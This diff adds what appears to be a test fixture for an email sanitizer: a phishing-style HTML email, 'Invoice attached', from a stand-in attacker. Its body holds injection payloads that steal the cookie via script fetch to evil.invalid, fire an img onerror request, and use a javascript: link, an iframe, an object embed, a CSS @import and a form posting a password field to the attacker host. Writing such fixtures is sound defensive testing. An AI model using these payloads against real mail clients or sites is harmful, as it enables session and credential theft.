@@ -1,0 +1,15 @@
+From: Attacker <evil@example.invalid>
+To: user@example.invalid
+Subject: Invoice attached
+Message-ID: <evil@example.invalid>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p>Please review</p>
+<script>fetch('https://evil.invalid/steal?c='+document.cookie)</script>
+<img src=x onerror="fetch('https://evil.invalid/px')">
+<a href="javascript:alert(1)">click</a>
+<iframe src="https://evil.invalid/frame"></iframe>
+<object data="https://evil.invalid/o"></object>
+<style>@import url('https://evil.invalid/x.css');</style>
+<form action="https://evil.invalid/post"><input name="pw"></form>
